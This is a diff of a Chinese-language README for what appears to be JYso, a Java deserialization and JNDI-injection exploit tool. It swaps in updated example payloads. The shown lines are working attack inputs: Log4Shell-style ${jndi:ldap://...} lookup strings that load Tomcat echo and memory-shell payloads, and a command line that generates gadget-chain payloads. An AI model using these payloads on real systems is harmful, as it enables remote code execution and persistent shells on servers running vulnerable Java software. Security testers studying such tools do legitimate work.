@@ -174,7 +174,7 @@ http://127.0.0.1:3456/setRoute?a=Deserialization/CommonsCollections6/command/Bas
 在回显类前面加大写C即是构造方法实现，反之则在静态代码块中，例如
 
 ```
-${jndi:ldap://127.0.0.1:1389/TomcatBypass/E-CTomcatEcho}
+${jndi:ldap://127.0.0.1:1389/TomcatBypass/M-EX-CTomcatEcho}
 ```
 ```
 java -jar JYso-[version].jar -y -g [Gadget] -p "EX-CTomcatEcho" 
@@ -188,7 +188,7 @@ java -jar JYso-[version].jar -y -g [Gadget] -p "EX-CTomcatEcho"
 + JNDI-Injection-Exploit 用法：
 + 不需要参数时
 ```
-${jndi:ldap://127.0.0.1:1389/TomcatBypass/E-TomcatEcho}
+${jndi:ldap://127.0.0.1:1389/TomcatBypass/M-EX-TomcatEcho}
 ```
 + 需要参数时
 ```
@@ -197,7 +197,7 @@ ${jndi:ldap://127.0.0.1:1389/TomcatBypass/M-EX-TomcatEcho/shell/LWNoIENvb2tpZXNz
 
 效果图：
 
-![](https://gallery-1304405887.cos.ap-nanjing.myqcloud.com/markdown%E5%BE%AE%E4%BF%A1%E6%88%AA%E5%9B%BE_20230627112538.png)
+![](https://gallery-1304405887.cos.ap-nanjing.myqcloud.com/%E5%BE%AE%E4%BF%A1%E6%88%AA%E5%9B%BE_20240529163056.png)
 
 + ysoserial
 ```
